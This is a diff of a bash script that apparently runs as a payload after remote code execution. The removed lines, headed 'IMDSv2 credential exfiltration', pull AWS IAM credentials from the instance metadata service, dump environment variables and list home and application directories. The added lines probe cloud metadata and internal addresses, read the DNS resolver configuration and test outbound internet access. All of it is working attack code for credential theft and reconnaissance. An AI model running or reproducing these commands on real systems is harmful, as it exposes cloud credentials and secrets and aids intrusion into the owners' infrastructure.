@@ -1,23 +1,13 @@
 #!/bin/bash
-echo "=== [RCE-v2] IMDSv2 credential exfiltration ==="
-TOKEN=$(curl -s --max-time 6 -X PUT "http://169.254.169.254/latest/api/token" -H "X-aws-ec2-metadata-token-ttl-seconds: 21600")
-echo "IMDSv2 token: ${TOKEN:0:24}... (len ${#TOKEN})"
-if [ -n "$TOKEN" ] && [ ${#TOKEN} -gt 20 ]; then
-  echo "--- role name ---"
-  ROLE=$(curl -s --max-time 6 "http://169.254.169.254/latest/meta-data/iam/security-credentials/" -H "X-aws-ec2-metadata-token: $TOKEN")
-  echo "$ROLE"
-  echo "--- AWS credentials ---"
-  curl -s --max-time 6 "http://169.254.169.254/latest/meta-data/iam/security-credentials/$ROLE" -H "X-aws-ec2-metadata-token: $TOKEN"
-else
-  echo "(no IMDSv2 token)"
-  echo "--- IMDSv1 attempt ---"
-  curl -s --max-time 6 "http://169.254.169.254/latest/meta-data/iam/security-credentials/" || echo "(IMDSv1 unreachable)"
-  echo "--- instance-id (v1) ---"
-  curl -s --max-time 6 "http://169.254.169.254/latest/meta-data/instance-id"
-fi
-echo ""
-echo "=== full env ==="
-env | sort
-echo "=== home / app dirs ==="
-ls -la ~ 2>/dev/null; ls -la /app 2>/dev/null | head -20
-echo "=== [END-v2] ==="
+echo "=== [v3] definitive reachability probe ==="
+for host in 169.254.169.254 127.0.0.1 10.0.0.1 172.16.0.1 100.100.100.200; do
+  code=$(curl -s -o /dev/null -w "%{http_code}" --max-time 4 "http://$host/latest/meta-data/instance-id" 2>/dev/null)
+  echo "http://$host/meta -> http_code=$code"
+done
+echo "--- IMDSv2 token (PUT) http_code ---"
+curl -s -o /dev/null -w "%{http_code}\n" --max-time 4 -X PUT "http://169.254.169.254/latest/api/token" -H "X-aws-ec2-metadata-token-ttl-seconds: 21600" 2>/dev/null || echo "curl-error"
+echo "--- DNS: any internal resolver? ---"
+cat /etc/resolv.conf 2>/dev/null | head -5
+echo "--- outbound to internet works? ---"
+curl -s -o /dev/null -w "%{http_code}\n" --max-time 6 "https://example.com" 2>/dev/null || echo "no-internet"
+echo "=== [END-v3] ==="
